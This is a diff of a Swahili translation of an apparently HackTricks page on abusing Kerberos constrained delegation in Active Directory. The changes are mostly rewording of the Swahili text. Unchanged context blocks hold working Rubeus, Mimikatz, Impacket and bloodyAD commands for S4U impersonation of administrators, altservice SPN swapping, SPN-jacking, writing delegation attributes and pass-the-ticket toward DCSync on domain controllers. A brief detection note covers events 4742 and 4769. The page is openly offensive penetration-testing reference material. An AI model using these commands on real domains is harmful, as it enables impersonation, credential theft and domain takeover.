@@ -1,21 +1,21 @@
-# Constrained Delegation
+# <span class="translation-source-anchor" id="constrained-delegation"></span>Uwakilishaji Wenye Vikwazo
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Constrained Delegation
+## <span class="translation-source-anchor" id="constrained-delegation-1"></span>Uwakilishaji Wenye Vikwazo
 
-Kwa kutumia hii, Domain admin anaweza **kuruhusu** kompyuta **kuiga mtumiaji au kompyuta** dhidi ya **service** yoyote ya mashine.
+Kwa kutumia hili, msimamizi wa Kikoa anaweza **kuruhusu** kompyuta **kuiga mtumiaji au kompyuta** dhidi ya **huduma** yoyote ya mashine.
 
-- **Service for User to self (_S4U2self_):** Akaunti yoyote ya **service inayomiliki SPN** inaweza kwa kawaida kupata TGS inayoielekea yenyewe kwa niaba ya mtumiaji yeyote. Ikiwa akaunti pia ina [TrustedToAuthForDelegation](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) (T2A4D) katika _userAccountControl_, TGS hiyo ni **forwardable**; jambo hili ndilo linalofanya protocol transition iwe na manufaa moja kwa moja kwa **classic constrained delegation**.
-- **Service for User to Proxy(_S4U2proxy_):** Akaunti ya **service** inaweza kupata TGS kwa niaba ya mtumiaji kwenda kwenye SPN zilizoorodheshwa katika **msDS-AllowedToDelegateTo**. Tiketi ya ushahidi inayotumika katika S4U2Proxy lazima iwe tiketi **forwardable** inayoelekea kwenye service inayofanya delegation: ama tiketi halisi ya client-to-service iliyokamatwa kutoka kwa mwathiriwa, au iliyozalishwa kwa kutumia **S4U2Self + T2A4D**.
+- **Huduma kwa Mtumiaji yenyewe (_S4U2self_):** **Akaunti yoyote ya huduma inayomiliki SPN** kwa kawaida inaweza kupata TGS kwa yenyewe kwa niaba ya mtumiaji yeyote. Ikiwa akaunti pia ina [TrustedToAuthForDelegation](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) (T2A4D) katika _userAccountControl_, TGS hiyo inaweza **kusambazwa mbele**, jambo linalofanya mpito wa itifaki kuwa muhimu moja kwa moja kwa **uwakilishaji wa kawaida wenye masharti**.
+- **Huduma kwa Mtumiaji kupitia Wakala (_S4U2proxy_):** **Akaunti ya huduma** inaweza kupata TGS kwa niaba ya mtumiaji kwa SPN zilizoorodheshwa katika **msDS-AllowedToDelegateTo**. Tiketi ya ushahidi inayotumika katika S4U2Proxy lazima iwe tiketi **inayoweza kusambazwa mbele** kwa huduma inayowakilisha: ama tiketi halisi ya mteja-kwa-huduma iliyonaswa kutoka kwa mwathiriwa au iliyozalishwa kwa kutumia **S4U2Self + T2A4D**.
 
-**Kumbuka**: Ikiwa mtumiaji amewekewa alama ya ‘_Account is sensitive and cannot be delegated_’ katika AD, au ni mwanachama wa **Protected Users**, kwa kawaida **hutaweza kuwaiga** kupitia constrained delegation. Katika domain za kisasa, pendelea kutumia nyenzo za **AES** badala ya kutegemea dhana za RC4 pekee unapolenga akaunti zilizowezeshwa kwa delegation.
+**Dokezo**: Ikiwa mtumiaji amewekwa alama ya ‘_Akaunti ni nyeti na haiwezi kuwakilishwa_’ katika AD, au ni mwanachama wa **Watumiaji Wanaolindwa**, kwa kawaida **hutaweza kuwaiga** kupitia uwakilishaji wenye masharti. Katika vikoa vya kisasa, pendelea nyenzo za **AES** badala ya dhana za kutumia RC4 pekee unapolenga akaunti zilizowezeshwa kwa uwakilishaji.
 
-Hii ina maana kwamba ukifanikiwa **kuiba hash ya service**, unaweza **kuwaiga watumiaji** na kupata **ufikiaji** kwa niaba yao kwenye **service** yoyote kupitia mashine zilizoonyeshwa (inawezekana **privesc**).
+Hii inamaanisha kuwa ukihatarisha **hashi ya huduma** , unaweza **kuwaiga watumiaji** na kupata **ufikiaji** kwa niaba yao kwa **huduma** yoyote kwenye mashine zilizoonyeshwa (uwezekano wa **kupandisha marupurupu**).
 
-Zaidi ya hayo, **hutapata tu ufikiaji wa service ambayo mtumiaji anaweza kuiga, bali pia wa service yoyote**, kwa sababu SPN (jina la service lililoombwa) haikaguliwi (sehemu hii haijasimbwa kwa njia fiche wala kutiwa saini kwenye tiketi). Kwa hiyo, ikiwa una ufikiaji wa **CIFS service**, unaweza pia kupata ufikiaji wa **HOST service** kwa kutumia flag ya `/altservice` katika Rubeus, kwa mfano. Udhaifu huohuo wa kubadilisha SPN hutumiwa vibaya na **Impacket getST -altservice** na zana nyingine.
+Zaidi ya hayo, **hutapata ufikiaji wa huduma tu ambayo mtumiaji anaweza kuiwakilisha, bali pia wa huduma yoyote** kwa sababu SPN (jina la huduma lililoombwa) halikaguliwi (sehemu hii ya tiketi haijasimbwa kwa njia fiche/haina sahihi ya kidijitali). Kwa hiyo, ikiwa una ufikiaji wa **huduma ya CIFS** , unaweza pia kupata ufikiaji wa **huduma ya HOST** kwa kutumia alama ya `/altservice` katika Rubeus, kwa mfano. Udhaifu huohuo wa kubadilisha SPN hutumiwa vibaya na **Impacket getST -altservice** na zana nyingine.
 
-Pia, kinachohitajika ili kutumia **DCSync** ni ufikiaji wa **LDAP service kwenye DC**.
+Pia, kinachohitajika ili kutumia vibaya **DCSync** ni ufikiaji wa **huduma ya LDAP kwenye DC**.
 
 ```bash:Enumerate
 # Powerview
@@ -35,33 +35,33 @@ bloodyAD -H dc.corp.local -d corp.local -u user -p 'Password123!' msldap constra
 bloodyAD -H dc.corp.local -d corp.local -u user -p 'Password123!' msldap s4u2proxy
 ```
 
-**Dokezo la operator:** usitegemee picha za skrini za **ADUC** au BloodHound pekee wakati wa kukagua **gMSA/sMSA**. Akaunti hizo mara nyingi huficha kichupo cha kawaida cha Delegation, kwa hivyo orodhesha moja kwa moja sifa ghafi za **`userAccountControl`** na **`msDS-AllowedToDelegateTo`**.
+**Dokezo kwa mwendeshaji:** usitegemee picha za skrini za **ADUC** au BloodHound pekee kwa ukaguzi wa **gMSA/sMSA** . Akaunti hizo mara nyingi hazionyeshi kichupo cha kawaida cha Uwakilishaji, kwa hiyo hesabu moja kwa moja sifa ghafi za **`userAccountControl`** na **`msDS-AllowedToDelegateTo`** .
 
 ```bash:Quick Way
 # Generate TGT + TGS impersonating a user knowing the hash
 Rubeus.exe s4u /user:sqlservice /domain:testlab.local /rc4:2b576acbe6bcfda7294d6bd18041b8fe /impersonateuser:administrator /msdsspn:"CIFS/dcorp-mssql.dollarcorp.moneycorp.local" /altservice:ldap /ptt
 ```
 
-### Protocol-transition dhidi ya Kerberos-only constrained delegation
+### <span class="translation-source-anchor" id="protocol-transition-vs-kerberos-only-constrained-delegation"></span>Uwakilishaji wenye mpito wa itifaki dhidi ya uwakilishaji wenye masharti wa Kerberos pekee
 
-Ikiwa akaunti iliyodhibitiwa ina **T2A4D**, kwa kawaida unaweza kukamilisha mnyororo mzima wa **`S4U2Self -> S4U2Proxy`** kwa kutumia service key/TGT pekee.<sup>[[2]](#references)</sup>
+Ikiwa akaunti iliyoathiriwa ina **T2A4D**, kwa kawaida unaweza kukamilisha mnyororo mzima wa **`S4U2Self -> S4U2Proxy`** kwa kutumia tu ufunguo/TGT ya huduma.<sup>[[2]](#references)</sup>
 
-Ikiwa ina **`msDS-AllowedToDelegateTo`** pekee (hali ya kawaida ya **"Use Kerberos only"**), delegation bado inaweza kutumika vibaya, lakini tiketi ya ushahidi kwa S4U2Proxy lazima iwe **forwardable user-to-service ticket** ya delegating service. Njia moja ni kunasa victim TGS kutoka **LSASS/ccache** na kuitumia katika hatua ya pili (`/tgs:` katika Rubeus). Tiketi ya S4U2Self isiyo **forwardable** haitoshi kwa classic constrained delegation; ikiwa hiyo ndiyo tiketi yako pekee ya ushahidi, angalia [Resource-based Constrained Delegation](resource-based-constrained-delegation.md) badala yake.<sup>[[2]](#references)</sup>
+Ikiwa ina **`msDS-AllowedToDelegateTo`** pekee (hali ya kawaida ya **"Tumia Kerberos pekee"** ), uwakilishaji bado unaweza kutumiwa vibaya, lakini tiketi ya ushahidi ya S4U2Proxy lazima iwe **tiketi inayoweza kusambazwa mbele ya mtumiaji-kwa-huduma** kwa huduma inayowakilisha. Njia moja ni kunasa TGS ya mwathiriwa kutoka **LSASS/ccache** na kuitumia katika hatua ya pili (`/tgs:` katika Rubeus). Tiketi ya S4U2Self **isiyoweza kusambazwa mbele** **haitoshi** kwa uwakilishaji wa kawaida wenye masharti; ikiwa hiyo ndiyo tiketi yako pekee ya ushahidi, angalia [Uwakilishaji Wenye Masharti Unaotegemea Rasilimali](resource-based-constrained-delegation.md) badala yake.<sup>[[2]](#references)</sup>
 
-Njia nyingine inayowezekana kwa masharti ni hatua ya kwanza ya [RBCD](resource-based-constrained-delegation.md) kwenda kwa delegating service: ikiwa itatoa tiketi ya **forwardable** kwa mtumiaji na service inayokusudiwa, tiketi hiyo inaweza kujaribiwa kama ushahidi kwa hatua ya baadaye ya Kerberos-only S4U2Proxy. Thibitisha flags za tiketi ya kwanza, SPN ya delegating service, allow-list yake ya malengo, na vizuizi vyovyote vya user delegation; udhibiti wa attribute ya RBCD pekee hauthibitishi hatua ya pili.
+Njia nyingine ya masharti ni kutumia kwanza hatua ya [RBCD](resource-based-constrained-delegation.md) kuelekea huduma inayowakilisha: ikiwa itatoa tiketi **inayoweza kusambazwa mbele** kwa mtumiaji na huduma lengwa, tiketi hiyo inaweza kujaribiwa kama ushahidi kwa hatua inayofuata ya S4U2Proxy ya Kerberos pekee. Thibitisha alama za tiketi ya kwanza, SPN ya huduma inayowakilisha, orodha yake ya walengwa wanaoruhusiwa, na vizuizi vyovyote vya uwakilishaji wa mtumiaji; kudhibiti sifa ya RBCD pekee hakuthibitishi hatua ya pili.
 
-### Maelezo kuhusu cross-domain constrained delegation (2025+)
+### <span class="translation-source-anchor" id="cross-domain-constrained-delegation-notes-2025"></span>Vidokezo kuhusu uwakilishaji wenye masharti wa vikoa tofauti (2025+)
 
-Tangu **Windows Server 2012/2012 R2**, KDC inasaidia **constrained delegation across domains/forests** kupitia viendelezi vya S4U2Proxy. Build za kisasa (Windows Server 2016–2025) zinaendeleza tabia hii na kuongeza PAC SIDs mbili kuashiria protocol transition:<sup>[[1]](#references)</sup>
+Tangu **Windows Server 2012/2012 R2** , KDC inasaidia **uwakilishaji wenye vizuizi kati ya vikoa/misitu** kupitia viendelezi vya S4U2Proxy. Matoleo ya kisasa (Windows Server 2016–2025) yanaendelea kudumisha tabia hii na kuongeza SID mbili za PAC kuashiria mpito wa itifaki:<sup>[[1]](#references)</sup>
 
-- `S-1-18-1` (**AUTHENTICATION_AUTHORITY_ASSERTED_IDENTITY**) wakati mtumiaji alipojithibitisha kwa njia ya kawaida.
-- `S-1-18-2` (**SERVICE_ASSERTED_IDENTITY**) wakati service ilipothibitisha utambulisho kupitia protocol transition.
+- `S-1-18-1` (**AUTHENTICATION_AUTHORITY_ASSERTED_IDENTITY**) mtumiaji anapothibitishwa kawaida.
+- `S-1-18-2` (**SERVICE_ASSERTED_IDENTITY**) huduma inapodai utambulisho kupitia mpito wa itifaki.
 
-Tarajia `SERVICE_ASSERTED_IDENTITY` ndani ya PAC wakati protocol transition inatumika across domains; hii inathibitisha kuwa hatua ya S4U2Proxy ilifaulu.<sup>[[1]](#references)</sup>
+Tarajia `SERVICE_ASSERTED_IDENTITY` ndani ya PAC wakati mpito wa itifaki unatumiwa kati ya vikoa, ikithibitisha kuwa hatua ya S4U2Proxy ilifaulu.<sup>[[1]](#references)</sup>
 
-### Zana za Impacket / Linux (altservice & full S4U)
+### <span class="translation-source-anchor" id="impacket--linux-tooling-altservice--full-s4u"></span>Zana za Impacket / Linux (altservice na S4U kamili)
 
-Impacket ya hivi karibuni (0.11.x+) inaonyesha mnyororo uleule wa S4U na ubadilishaji wa SPN kama Rubeus:<sup>[[2]](#references)</sup>
+Matoleo ya hivi karibuni ya Impacket (0.11.x+) yanaonyesha mnyororo uleule wa S4U na ubadilishaji wa SPN kama Rubeus:<sup>[[2]](#references)</sup>
 
 ```bash
 # Get TGT for delegating service (hash/aes)
@@ -82,18 +82,18 @@ tgssub.py -in Administrator.ccache -out Administrator_HOST.ccache -altservice ho
 export KRB5CCNAME=Administrator_HOST.ccache
 ```
 
-Ikiwa unapendelea kutengeneza ST ya mtumiaji kwanza (kwa mfano, ukiwa na hash ya offline pekee), tumia **ticketer.py** pamoja na **getST.py** kwa S4U2Proxy. **tgssub.py** pia ni muhimu ikiwa tayari una ccache inayofanya kazi na unahitaji tu kubadilisha service class kwa host hiyo hiyo. Angalia issue #1713 ya Impacket iliyo wazi kwa matatizo yanayojulikana kwa sasa (KRB_AP_ERR_MODIFIED wakati ST iliyotengenezwa haiendani na ufunguo wa SPN).<sup>[[2]](#references)</sup>
+Ukipendelea kutengeneza ST ya mtumiaji kwanza (kwa mfano, ukiwa na heshi ya nje ya mtandao pekee), unganisha **ticketer.py** na **getST.py** kwa S4U2Proxy. `tgssub.py` pia ni muhimu ikiwa tayari una ccache inayofanya kazi na unahitaji tu kubadilisha aina ya huduma kwa seva pangishi hiyo hiyo. Tazama suala la Impacket lililo wazi #1713 kwa matatizo ya sasa (KRB_AP_ERR_MODIFIED wakati ST iliyoghushiwa hailingani na ufunguo wa SPN).<sup>[[2]](#references)</sup>
 
-### SPN-jacking: kuelekeza upya lengo la constrained delegation
+### <span class="translation-source-anchor" id="spn-jacking-redirecting-a-constrained-delegation-target"></span>SPN-jacking: kuelekeza upya lengo la uwakilishaji wenye vizuizi
 
-Classic constrained delegation huidhinisha **mfuatano wa SPN** katika `msDS-AllowedToDelegateTo`, si SID ya lengo isiyobadilika. Wakati wa S4U2Proxy, KDC hutafuta akaunti ambayo kwa sasa inamiliki SPN hiyo na kusimba tiketi ya huduma kwa kutumia ufunguo wa muda mrefu wa akaunti hiyo. Kwa hivyo, kudhibiti akaunti ya delegating pamoja na `WriteSPN` kwenye akaunti nyingine ya service/computer kunaweza kuelekeza upya kizuizi cha delegation kisichobadilika bila `SeEnableDelegationPrivilege`.<sup>[[5]](#references)[[6]](#references)</sup>
+Uwakilishaji wa kawaida wenye vizuizi huidhinisha **mfuatano wa SPN** katika `msDS-AllowedToDelegateTo`, wala si SID ya lengo isiyoweza kubadilishwa. Wakati wa S4U2Proxy, KDC hutafuta akaunti inayomiliki SPN hiyo kwa sasa na kusimba tiketi ya huduma kwa kutumia ufunguo wa muda mrefu wa akaunti hiyo. Kwa hiyo, udhibiti wa akaunti inayowakilisha pamoja na `WriteSPN` kwenye akaunti nyingine ya huduma/kompyuta unaweza kuelekeza upya kizuizi cha uwakilishaji kisichobadilishwa bila `SeEnableDelegationPrivilege`.<sup>[[5]](#references)[[6]](#references)</sup>
 
 Kuna aina mbili:<sup>[[5]](#references)</sup>
 
-- **Ghost SPN-jacking:** SPN iliyoruhusiwa imeachwa bila mmiliki kwa sababu mmiliki wake wa zamani alifutwa, akapewa jina jipya, au SPN iliondolewa kwake. Iongeze moja kwa moja kwenye akaunti lengwa unayotaka.
-- **Live SPN-jacking:** SPN bado inamilikiwa na akaunti chanzo. Uthibitishaji wa duplicate-SPN kwa kawaida huzuia kuiandika kwenye akaunti lengwa, kwa hivyo `WriteSPN` inahitajika kwenye objekti zote mbili: iondoe kwenye chanzo, iongeze kwenye lengo, pata tiketi, kisha urejeshe usajili wa awali.
+- **SPN-jacking ya Ghost:** SPN iliyoruhusiwa haina mmiliki kwa sababu mmiliki wake wa awali alifutwa, akapewa jina jipya, au SPN iliondolewa. Iongeze moja kwa moja kwenye akaunti lengwa unalotaka.
+- **SPN-jacking ya moja kwa moja:** SPN bado inamilikiwa na akaunti chanzo. Uthibitishaji wa SPN rudufu kwa kawaida huzuia kuiandika kwenye lengwa, kwa hiyo `WriteSPN` inahitajika kwenye vitu vyote viwili: iondoe kwenye chanzo, iongeze kwenye lengo, pata tiketi, kisha urejeshe usajili wa awali.
 
-Mtiririko ufuatao wa Linux uliofupishwa huhamisha SPN iliyoruhusiwa, huendesha S4U kama principal aliyeathiriwa wa delegating, na kubadilisha jina la huduma la tiketi liwe huduma inayofaa kwenye lengo jipya.<sup>[[5]](#references)[[6]](#references)</sup>
+Mtiririko wa Linux uliofupishwa hapa chini huhamisha SPN iliyoruhusiwa, huendesha S4U kama principal inayowakilisha iliyoathiriwa, na kubadilisha jina la huduma la tiketi kuwa huduma inayofaa kwenye lengo jipya.<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```bash
 # Omit this deletion for a ghost SPN
@@ -108,13 +108,13 @@ getST.py -dc-ip "$DC_IP" -spn "$DELEGATED_SPN" \
   "$DOMAIN/$DELEGATING_ACCOUNT:$DELEGATING_PASSWORD"
 ```
 
-`-altservice` ni primitive ya pili, tofauti. Tiketi ya S4U2Proxy ilisimbwa kwa akaunti ambayo sasa inamiliki `$DELEGATED_SPN`; kwa kuwa jina la huduma la tiketi (`sname`) liko nje ya sehemu ya tiketi iliyosimbwa, tooling inaweza kubadilisha service class/hostname na kuweka nyingine ambayo huduma yake hutumia key hiyo hiyo ya akaunti. SPN-jacking hubadilisha kwanza **key ya akaunti gani** inayolinda tiketi, huku ubadilishaji wa service class ukibadilisha **mahali tiketi hiyo inawasilishwa**.<sup>[[5]](#references)[[6]](#references)</sup>
+`-altservice` ni mbinu ya pili iliyo tofauti. Tiketi ya S4U2Proxy ilisimbwa kwa akaunti ambayo sasa inamiliki `$DELEGATED_SPN`; kwa kuwa jina la huduma la tiketi (`sname`) liko nje ya kiini cha tiketi kilichosimbwa, zana zinaweza kubadilisha aina nyingine ya huduma/jina la seva pangishi ambayo huduma yake hutumia ufunguo huohuo wa akaunti. SPN-jacking kwanza hubadilisha **ufunguo wa akaunti unaolinda** tiketi, huku ubadilishaji wa aina ya huduma hubadilisha **mahali tiketi hiyo inapowasilishwa**.<sup>[[5]](#references)[[6]](#references)</sup>
 
-Kwa jacking ya live, geuza mpangilio wa LDAP writes hizo mbili mara tu baada ya kupata tiketi ili kuepuka kuvuruga huduma halali. Kwenye DCs zilizo na computer-account auditing iliyowezeshwa, tafuta Security event **4742** ambapo `servicePrincipalName` imeondolewa kwenye kompyuta moja na kuongezwa kwenye nyingine muda mfupi baadaye, hasa pale hostname ya SPN inapotofautiana na `dNSHostName` ya lengwa. Linganisha na event **4769**: S4U2Self huwasilisha akaunti ileile kama client/service, ilhali S4U2Proxy hujaza **Transited Services**.<sup>[[5]](#references)</sup>
+Kwa jacking ya moja kwa moja, rudisha nyuma mabadiliko hayo mawili ya LDAP mara tu baada ya kupata tiketi ili kuepuka kuathiri huduma halali. Kwenye DC zilizo na ukaguzi wa akaunti za kompyuta uliowezeshwa, tafuta tukio la Usalama **4742** ambapo `servicePrincipalName` imeondolewa kwenye kompyuta moja na kuongezwa kwa nyingine muda mfupi baadaye, hasa wakati jina la seva pangishi la SPN linatofautiana na `dNSHostName` ya lengwa. Linganisha na tukio la **4769**: S4U2Self huwasilisha akaunti ileile kama mteja/huduma, huku S4U2Proxy ikijaza **Huduma Zilizopitiwa**.<sup>[[5]](#references)</sup>
 
-### Kusanidi delegation kwenye akaunti unayodhibiti
+### <span class="translation-source-anchor" id="configuring-delegation-on-a-controlled-account"></span>Kusanidi uwakilishaji kwenye akaunti inayodhibitiwa
 
-Njia hii inahitaji **ruhusa halisi ya kuandika** kwenye sifa za delegation za akaunti ya kompyuta au huduma (kwa mfano, `GenericAll`, au `WriteDACL` ikifuatiwa na mabadiliko ya ACL) **pamoja na** haki ya mtumiaji ya `SeEnableDelegationPrivilege` kwa akaunti inayofanya mabadiliko ya LDAP. Microsoft inahitaji haki hiyo wakati `msDS-AllowedToDelegateTo` inaporekebishwa; haki za kudhibiti object pekee haziepuki sharti hilo. Hakikisha masharti yote mawili yametimizwa kabla ya kutumia LDAP client kama **bloodyAD** kuweka delegation ya protocol-transition.<sup>[[Microsoft ADTS modify-operation security checks](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c714e48c-ea21-48b0-913d-fc065ab3dda3)]</sup>
+Njia hii inahitaji **ruhusa bora ya kuandika** kwenye sifa za uwakilishaji za akaunti ya kompyuta au huduma (kwa mfano, `GenericAll`, au `WriteDACL` ikifuatiwa na mabadiliko ya ACL) **na** haki ya mtumiaji ya `SeEnableDelegationPrivilege` kwa akaunti inayofanya mabadiliko ya LDAP. Microsoft inahitaji ruhusa hiyo wakati `msDS-AllowedToDelegateTo` inaporekebishwa; haki za udhibiti wa kitu pekee hazikwepi hitaji hilo. Kagua masharti yote mawili ya awali kabla ya kutumia mteja wa LDAP kama vile **bloodyAD** kuweka ugawaji wa ugawaji wa mpito wa itifaki.<sup>[[Microsoft ADTS modify-operation security checks](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/c714e48c-ea21-48b0-913d-fc065ab3dda3)]</sup>
 
 ```bash
 # Set TRUSTED_TO_AUTH_FOR_DELEGATION and point delegation to CIFS/DC
@@ -122,7 +122,7 @@ KRB5CCNAME=owned.ccache bloodyAD -d corp.local -k --host dc.corp.local add uac W
 KRB5CCNAME=owned.ccache bloodyAD -d corp.local -k --host dc.corp.local set object WEBSRV$ msDS-AllowedToDelegateTo -v 'cifs/dc.corp.local'
 ```
 
-Akaunti ya kompyuta iliyopo inaweza kuwa mgombea hata kama `ms-DS-MachineAccountQuota` ni sifuri; quota hiyo huweka kikomo kwa njia chaguomsingi ya kuunda kompyuta mpya, si haki za kutumia object iliyopo. Ili kutumia delegation iliyosanidiwa, unahitaji pia kudhibiti key au password ya akaunti inayokabidhi, service principal name halali, na mtumiaji lengwa ambaye credentials zake zinaweza kukabidhiwa. Masharti haya na ufikiaji halisi wa directory lazima vikaguliwe kando.
+Akaunti iliyopo ya kompyuta inaweza kuwa mgombea hata kama `ms-DS-MachineAccountQuota` ni sifuri; kiwango hicho kinaweka kikomo kwa njia chaguomsingi ya kuunda kompyuta mpya, si haki za kufikia kitu kilichopo. Ili kutumia ugawaji uliosanidiwa, unahitaji pia udhibiti wa ufunguo au nenosiri la akaunti inayokabidhi, jina kuu halali la huduma, na mtumiaji lengwa ambaye vitambulisho vyake vinaweza kukabidhiwa. Masharti haya na ufikiaji halisi wa saraka lazima vikaguliwe kando.
 
 - Hatua ya 1: **Pata TGT ya huduma iliyoruhusiwa**
 
@@ -146,11 +146,11 @@ tgt::ask /user:dcorp-adminsrv$ /domain:sub.domain.local /rc4:8c6264140d5ae7d03f7
 ```
 
 > [!WARNING]
-> Kuna **njia nyingine za kupata tiketi ya TGT** au **RC4** au **AES256** bila kuwa SYSTEM kwenye kompyuta, kama vile Printer Bug na unconstrained delegation, NTLM relaying na matumizi mabaya ya Active Directory Certificate Service
+> Kuna **njia nyingine za kupata tiketi ya TGT** au **RC4** au **AES256** bila kuwa SYSTEM kwenye kompyuta, kama vile Printer Bug na ugawaji usio na vizuizi, uelekezaji upya wa NTLM na matumizi mabaya ya Active Directory Certificate Service
 >
-> **Ukiwa tu na hiyo tiketi ya TGT (au hash yake), unaweza kutekeleza shambulio hili bila kuathiri kompyuta nzima.**
+> **Kuwa tu na tiketi hiyo ya TGT (au heshi yake) kunakuwezesha kutekeleza shambulio hili bila kuhatarisha kompyuta nzima.**
 
-- Hatua ya 2: **Pata TGS ya huduma huku ukimwakilisha mtumiaji**
+- Hatua ya 2: **Pata TGS ya huduma huku ukijifanya kuwa mtumiaji**
 
 ```bash:Using Rubeus
 # Obtain a TGS of the Administrator user to self
@@ -180,15 +180,15 @@ tgs::s4u /tgt:TGT_dcorpadminsrv$@DOLLARCORP.MONEYCORP.LOCAL_krbtgt~dollarcorp.mo
 Invoke-Mimikatz -Command '"kerberos::ptt TGS_Administrator@dollarcorp.moneycorp.local@DOLLARCORP.MONEYCORP.LOCAL_ldap~ dcorp-dc.dollarcorp.moneycorp.LOCAL@DOLLARCORP.MONEYCORP.LOCAL_ALT.kirbi"'
 ```
 
-[**Maelezo zaidi katika ired.team.**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation) na [**https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61**](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)<sup>[[3]](#references)[[4]](#references)</sup>
+[**Maelezo zaidi kwenye ired.team.**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation) na [**https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61**](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)<sup>[[3]](#references)[[4]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Muhtasari wa Kerberos Constrained Delegation (Microsoft Learn, 2025)](https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-constrained-delegation-overview)
-- [2] [Kutumia Vibaya Delegation kwa Impacket (Sehemu ya 2): Constrained Delegation (Black Hills, 2025)](https://www.blackhillsinfosec.com/abusing-delegation-with-impacket-part-2/)
-- [3] [Kerberos Constrained Delegation (ired.team)](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation)
-- [4] [Kerberosity Imeua Domain: Muhtasari wa Kerberos wa Mashambulizi (SpecterOps)](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)
-- [5] [Elad Shamir - SPN-jacking: Kisa cha Pekee katika Matumizi Mabaya ya WriteSPN](https://www.semperis.com/blog/spn-jacking-an-edge-case-in-writespn-abuse/)
-- [6] [0xdf - HTB Pirate](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
+- [1] [Muhtasari wa Ugawaji Wenye Vizuizi wa Kerberos (Microsoft Learn, 2025)](https://learn.microsoft.com/en-us/windows-server/security/kerberos/kerberos-constrained-delegation-overview)
+- [2] [Matumizi Mabaya ya Ugawaji kwa Impacket (Sehemu ya 2): Ugawaji Wenye Vizuizi (Black Hills, 2025)](https://www.blackhillsinfosec.com/abusing-delegation-with-impacket-part-2/)
+- [3] [Ugawaji Wenye Vizuizi wa Kerberos (ired.team)](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-kerberos-constrained-delegation)
+- [4] [Kerberosity Iliua Kikoa: Muhtasari wa Kerberos wa Mashambulizi (SpecterOps)](https://posts.specterops.io/kerberosity-killed-the-domain-an-offensive-kerberos-overview-eb04b1402c61)
+- [5] [Elad Shamir - SPN-jacking: Kisa Adimu cha Matumizi Mabaya ya WriteSPN](https://www.semperis.com/blog/spn-jacking-an-edge-case-in-writespn-abuse/)
+- [6] [0xdf - HTB Maharamia](https://0xdf.gitlab.io/2026/09/05/htb-pirate.html)
 
 {{#include ../../banners/hacktricks-training.md}}
